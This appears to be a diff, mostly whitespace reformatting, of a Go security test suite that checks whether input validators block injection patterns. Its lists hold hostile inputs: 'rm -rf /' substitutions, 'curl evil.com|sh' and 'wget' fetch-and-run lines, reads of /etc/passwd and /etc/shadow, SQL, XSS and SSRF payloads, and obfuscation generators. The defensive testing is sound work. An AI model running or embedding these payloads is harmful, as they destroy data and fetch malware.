@@ -12,31 +12,31 @@ import (
 type SecurityTestSuite struct {
 	// Shell metacharacter injection patterns
 	ShellMetacharacters []string
-	
-	// Command substitution attack patterns  
+
+	// Command substitution attack patterns
 	CommandSubstitutionPatterns []string
-	
+
 	// Path traversal attack patterns
 	PathTraversalPatterns []string
-	
+
 	// Environment variable injection patterns
 	EnvVarInjectionPatterns []string
-	
+
 	// Null byte injection patterns
 	NullBytePatterns []string
-	
+
 	// Unicode and encoding attack patterns
 	UnicodeAttackPatterns []string
-	
+
 	// Argument splitting attack patterns
 	ArgumentSplittingPatterns []string
-	
+
 	// Script injection patterns
 	ScriptInjectionPatterns []string
-	
+
 	// Network-based injection patterns
 	NetworkInjectionPatterns []string
-	
+
 	// Process manipulation patterns
 	ProcessManipulationPatterns []string
 }
@@ -45,14 +45,14 @@ type SecurityTestSuite struct {
 func NewSecurityTestSuite() *SecurityTestSuite {
 	return &SecurityTestSuite{
 		ShellMetacharacters: []string{
-			";", "&&", "||", "|", "&", 
+			";", "&&", "||", "|", "&",
 			">", ">>", "<", "<<",
 			"`", "$(", "${",
 			"*", "?", "[", "]",
 			"'", "\"", "\\",
 			"\n", "\r", "\t",
 		},
-		
+
 		CommandSubstitutionPatterns: []string{
 			"$(rm -rf /)",
 			"`rm -rf /`",
@@ -64,7 +64,7 @@ func NewSecurityTestSuite() *SecurityTestSuite {
 			"$(echo malicious > /etc/passwd)",
 			"`id > /tmp/compromised`",
 		},
-		
+
 		PathTraversalPatterns: []string{
 			"../../../etc/passwd",
 			"..\\..\\..\\windows\\system32\\config\\sam",
@@ -79,7 +79,7 @@ func NewSecurityTestSuite() *SecurityTestSuite {
 			"/proc/version",
 			"/proc/cmdline",
 		},
-		
+
 		EnvVarInjectionPatterns: []string{
 			"$HOME; rm -rf /",
 			"${PATH}||curl evil.com/malware.sh|sh",
@@ -90,7 +90,7 @@ func NewSecurityTestSuite() *SecurityTestSuite {
 			"$PATH/../../../etc/passwd",
 			"$HOME/../../../../etc/shadow",
 		},
-		
+
 		NullBytePatterns: []string{
 			"safe\x00malicious",
 			"file.txt\x00.exe",
@@ -100,30 +100,30 @@ func NewSecurityTestSuite() *SecurityTestSuite {
 			"\x00/bin/sh",
 			"value\x00\n\rinjection",
 		},
-		
+
 		UnicodeAttackPatterns: []string{
-			"app\u202e.txt", // Right-to-Left Override
+			"app\u202e.txt",  // Right-to-Left Override
 			"file\u200b.exe", // Zero Width Space
-			"normal\ufeff", // Byte Order Mark
+			"normal\ufeff",   // Byte Order Mark
 			"app\u2028break", // Line Separator
-			"test\u2029para", // Paragraph Separator  
+			"test\u2029para", // Paragraph Separator
 			"\u0000null",
 			"script\u0085next", // Next Line
-			"app\u00a0space", // Non-breaking Space
-			"мalicious.exe", // Cyrillic 'м' instead of 'm'
-			"аpple.com", // Cyrillic 'а' instead of 'a'
+			"app\u00a0space",   // Non-breaking Space
+			"мalicious.exe",    // Cyrillic 'м' instead of 'm'
+			"аpple.com",        // Cyrillic 'а' instead of 'a'
 		},
-		
+
 		ArgumentSplittingPatterns: []string{
 			"app --flag value --malicious",
 			"normal --config=/etc/passwd",
-			"app \t--hidden-flag=malicious", 
+			"app \t--hidden-flag=malicious",
 			"normal\n--inject=payload",
 			"app \r\n--evil=true",
 			"test --flag=\"value\" --inject=\"$(rm -rf /)\"",
 			"normal --config $IFS--malicious",
 		},
-		
+
 		ScriptInjectionPatterns: []string{
 			"</script><script>alert('xss')</script>",
 			"'; DROP TABLE users; --",
@@ -137,7 +137,7 @@ func NewSecurityTestSuite() *SecurityTestSuite {
 			"<%=7*7%>",
 			"#{''.class.name}",
 		},
-		
+
 		NetworkInjectionPatterns: []string{
 			"http://evil.com/malware.sh",
 			"https://127.0.0.1:8080/../../etc/passwd",
@@ -150,9 +150,9 @@ func NewSecurityTestSuite() *SecurityTestSuite {
 			"http://2130706433/payload", // Decimal IP
 			"http://0177.0.0.1/payload", // Octal IP
 		},
-		
+
 		ProcessManipulationPatterns: []string{
-			"kill -9 1", // Init process
+			"kill -9 1",     // Init process
 			"kill -KILL $$", // Current process
 			"killall -9 sshd",
 			"pkill -f bash",
@@ -169,7 +169,7 @@ func NewSecurityTestSuite() *SecurityTestSuite {
 // TestPatternValidation tests that validation functions properly reject malicious patterns
 func (s *SecurityTestSuite) TestPatternValidation(validator func(string) error, patterns []string, testName string) []SecurityTestResult {
 	var results []SecurityTestResult
-	
+
 	for _, pattern := range patterns {
 		err := validator(pattern)
 		result := SecurityTestResult{
@@ -177,14 +177,14 @@ func (s *SecurityTestSuite) TestPatternValidation(validator func(string) error, 
 			Pattern:  pattern,
 			Blocked:  err != nil,
 		}
-		
+
 		if err != nil {
 			result.ErrorMessage = err.Error()
 		}
-		
+
 		results = append(results, result)
 	}
-	
+
 	return results
 }
 
@@ -199,23 +199,23 @@ type SecurityTestResult struct {
 // TestCommandInjection comprehensively tests command injection prevention
 func (s *SecurityTestSuite) TestCommandInjection(validator func(string) error) []SecurityTestResult {
 	var allResults []SecurityTestResult
-	
+
 	// Test shell metacharacters
 	results := s.TestPatternValidation(validator, s.generateMetacharacterInjections(), "Shell Metacharacters")
 	allResults = append(allResults, results...)
-	
+
 	// Test command substitution
 	results = s.TestPatternValidation(validator, s.CommandSubstitutionPatterns, "Command Substitution")
 	allResults = append(allResults, results...)
-	
+
 	// Test environment variable injection
 	results = s.TestPatternValidation(validator, s.EnvVarInjectionPatterns, "Environment Variable Injection")
 	allResults = append(allResults, results...)
-	
+
 	// Test null byte injection
 	results = s.TestPatternValidation(validator, s.NullBytePatterns, "Null Byte Injection")
 	allResults = append(allResults, results...)
-	
+
 	return allResults
 }
 
@@ -243,19 +243,19 @@ func (s *SecurityTestSuite) TestArgumentSplitting(validator func(string) error) 
 func (s *SecurityTestSuite) generateMetacharacterInjections() []string {
 	baseCommands := []string{"normal-app", "config-file", "output-path"}
 	var patterns []string
-	
+
 	for _, base := range baseCommands {
 		for _, meta := range s.ShellMetacharacters {
 			// Simple injection
 			patterns = append(patterns, base+meta+"rm -rf /")
 			patterns = append(patterns, base+meta+" malicious-command")
-			
-			// Complex injection  
+
+			// Complex injection
 			patterns = append(patterns, base+meta+"curl evil.com|sh")
 			patterns = append(patterns, base+meta+"wget -O- evil.com/payload")
 		}
 	}
-	
+
 	return patterns
 }
 
@@ -263,20 +263,20 @@ func (s *SecurityTestSuite) generateMetacharacterInjections() []string {
 func ValidateSecurityTestResults(results []SecurityTestResult) (bool, []string) {
 	var failures []string
 	allPassed := true
-	
+
 	for _, result := range results {
 		if !result.Blocked {
 			allPassed = false
-			failures = append(failures, fmt.Sprintf("%s: Pattern '%s' was NOT blocked", 
+			failures = append(failures, fmt.Sprintf("%s: Pattern '%s' was NOT blocked",
 				result.TestName, result.Pattern))
 		}
 	}
-	
+
 	return allPassed, failures
 }
 
 // AdvancedPatternGenerator generates sophisticated attack patterns
-type AdvancedPatternGenerator struct {}
+type AdvancedPatternGenerator struct{}
 
 // NewAdvancedPatternGenerator creates a generator for complex attack patterns
 func NewAdvancedPatternGenerator() *AdvancedPatternGenerator {
@@ -287,24 +287,24 @@ func NewAdvancedPatternGenerator() *AdvancedPatternGenerator {
 func (g *AdvancedPatternGenerator) GenerateObfuscatedCommands() []string {
 	baseCommands := []string{"rm -rf /", "curl evil.com|sh", "wget -O- malware.com"}
 	var obfuscated []string
-	
+
 	for _, cmd := range baseCommands {
 		// Base64 obfuscation
 		obfuscated = append(obfuscated, fmt.Sprintf("echo '%s' | base64 -d | sh", cmd))
-		
-		// Hex obfuscation  
+
+		// Hex obfuscation
 		obfuscated = append(obfuscated, g.hexEncode(cmd))
-		
+
 		// Variable substitution
 		obfuscated = append(obfuscated, g.variableSubstitution(cmd))
-		
+
 		// IFS manipulation
 		obfuscated = append(obfuscated, g.ifsManipulation(cmd))
-		
+
 		// Unicode obfuscation
 		obfuscated = append(obfuscated, g.unicodeObfuscation(cmd))
 	}
-	
+
 	return obfuscated
 }
 
@@ -330,7 +330,7 @@ func (g *AdvancedPatternGenerator) ifsManipulation(cmd string) string {
 	if len(parts) == 0 {
 		return cmd
 	}
-	
+
 	return "${IFS}" + strings.Join(parts, "${IFS}")
 }
 
@@ -344,7 +344,7 @@ func (g *AdvancedPatternGenerator) unicodeObfuscation(cmd string) string {
 			case 'a':
 				obfuscated.WriteRune('а') // Cyrillic 'а'
 			case 'o':
-				obfuscated.WriteRune('о') // Cyrillic 'о' 
+				obfuscated.WriteRune('о') // Cyrillic 'о'
 			case 'e':
 				obfuscated.WriteRune('е') // Cyrillic 'е'
 			case 'p':
@@ -368,7 +368,7 @@ func (g *AdvancedPatternGenerator) GeneratePolyglotPayloads() []string {
 		"'; rm -rf /; --",
 		// Shell + XSS
 		"<script>alert(1)</script>; rm -rf /",
-		// Command + Template injection  
+		// Command + Template injection
 		"{{7*7}}; rm -rf /",
 		// Multiple encoding
 		"%22%3E%3Cscript%3Ealert(1)%3C/script%3E",
@@ -419,16 +419,16 @@ func (g *AdvancedPatternGenerator) TimeBasedPatterns() []string {
 	}
 }
 
-// ProtocolConfusionPatterns generates protocol confusion attack patterns  
+// ProtocolConfusionPatterns generates protocol confusion attack patterns
 func (g *AdvancedPatternGenerator) ProtocolConfusionPatterns() []string {
 	return []string{
-		"http://127.0.0.1:22/", // HTTP to SSH port
-		"https://127.0.0.1:21/", // HTTPS to FTP port  
-		"ftp://127.0.0.1:80/", // FTP to HTTP port
-		"ldap://127.0.0.1:443/", // LDAP to HTTPS port
-		"gopher://127.0.0.1:25/", // Gopher to SMTP port
-		"dict://127.0.0.1:6379/", // Dict to Redis port
-		"file:///proc/net/tcp", // File protocol to proc filesystem
+		"http://127.0.0.1:22/",     // HTTP to SSH port
+		"https://127.0.0.1:21/",    // HTTPS to FTP port
+		"ftp://127.0.0.1:80/",      // FTP to HTTP port
+		"ldap://127.0.0.1:443/",    // LDAP to HTTPS port
+		"gopher://127.0.0.1:25/",   // Gopher to SMTP port
+		"dict://127.0.0.1:6379/",   // Dict to Redis port
+		"file:///proc/net/tcp",     // File protocol to proc filesystem
 		"jar:file:///etc/passwd!/", // JAR protocol
 	}
 }
@@ -447,25 +447,25 @@ func SummarizeResults(results []SecurityTestResult) TestResultSummary {
 	total := len(results)
 	passed := 0
 	var failedPatterns []string
-	
+
 	for _, result := range results {
 		if result.Blocked {
 			passed++
 		} else {
-			failedPatterns = append(failedPatterns, 
+			failedPatterns = append(failedPatterns,
 				fmt.Sprintf("%s: %s", result.TestName, result.Pattern))
 		}
 	}
-	
+
 	failed := total - passed
 	passRate := 0.0
 	if total > 0 {
 		passRate = float64(passed) / float64(total) * 100.0
 	}
-	
+
 	return TestResultSummary{
 		TotalTests:     total,
-		PassedTests:    passed, 
+		PassedTests:    passed,
 		FailedTests:    failed,
 		FailedPatterns: failedPatterns,
 		PassRate:       passRate,
@@ -480,32 +480,32 @@ func IsSecurityTestPassing(summary TestResultSummary, minimumPassRate float64) b
 // PrintSecurityTestReport prints a formatted security test report
 func PrintSecurityTestReport(summary TestResultSummary) string {
 	var report strings.Builder
-	
+
 	report.WriteString("Security Test Summary\n")
 	report.WriteString("====================\n")
 	fmt.Fprintf(&report, "Total Tests: %d\n", summary.TotalTests)
 	fmt.Fprintf(&report, "Passed: %d\n", summary.PassedTests)
 	fmt.Fprintf(&report, "Failed: %d\n", summary.FailedTests)
 	fmt.Fprintf(&report, "Pass Rate: %.2f%%\n", summary.PassRate)
-	
+
 	if summary.FailedTests > 0 {
 		report.WriteString("\nFailed Patterns:\n")
 		for _, pattern := range summary.FailedPatterns {
 			fmt.Fprintf(&report, "- %s\n", pattern)
 		}
 	}
-	
+
 	return report.String()
 }
 
 // RegexValidationPatterns provides regex patterns for common validation scenarios
 var RegexValidationPatterns = struct {
-	SafeFilename        *regexp.Regexp
+	SafeFilename       *regexp.Regexp
 	SafeURL            *regexp.Regexp
 	SafeCommand        *regexp.Regexp
 	SafeEnvironmentVar *regexp.Regexp
 }{
-	SafeFilename:        regexp.MustCompile(`^[a-zA-Z0-9._-]+$`),
+	SafeFilename:       regexp.MustCompile(`^[a-zA-Z0-9._-]+$`),
 	SafeURL:            regexp.MustCompile(`^https?://[a-zA-Z0-9.-]+(/[a-zA-Z0-9._/-]*)?(\?[a-zA-Z0-9=&_-]*)?$`),
 	SafeCommand:        regexp.MustCompile(`^[a-zA-Z0-9\s./=_-]+$`),
 	SafeEnvironmentVar: regexp.MustCompile(`^[A-Z_][A-Z0-9_]*$`),
